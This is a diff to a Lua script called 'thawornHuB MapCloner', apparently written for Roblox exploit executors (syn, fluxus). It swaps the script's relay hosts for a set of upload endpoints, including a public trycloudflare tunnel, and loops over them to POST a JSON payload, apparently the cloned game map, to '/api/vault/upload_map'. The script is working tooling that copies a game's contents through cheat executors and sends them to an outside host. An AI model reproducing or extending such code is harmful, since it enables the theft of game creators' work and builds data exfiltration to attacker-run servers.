@@ -5,7 +5,13 @@
 -- ==============================================================================
 
 local SCRIPT_NAME = "thawornHuB MapCloner"
-local RELAY_HOSTS = { "192.168.10.79:34872", "127.0.0.1:34872", "10.0.2.2:34872" }
+local RELAY_ENDPOINTS = {
+    "https://hispanic-perfect-transaction-reminder.trycloudflare.com/api/vault/upload_map",
+    "http://192.168.10.79:34872/api/vault/upload_map",
+    "http://100.108.155.36:34872/api/vault/upload_map",
+    "http://127.0.0.1:34872/api/vault/upload_map"
+}
+
 
 -- 1. Create Floating Visual On-Screen HUD for Mobile Feedback
 local function createHUD()
@@ -253,10 +259,10 @@ task.spawn(function()
         local requestFn = (syn and syn.request) or (http and http.request) or http_request or (fluxus and fluxus.request) or request
         local uploaded = false
 
-        for _, host in ipairs(RELAY_HOSTS) do
+        for _, endpointUrl in ipairs(RELAY_ENDPOINTS) do
             if requestFn then
                 local okReq, resReq = pcall(requestFn, {
-                    Url = "http://" .. host .. "/api/vault/upload_map",
+                    Url = endpointUrl,
                     Method = "POST",
                     Headers = { ["Content-Type"] = "application/json" },
                     Body = jsonPayload
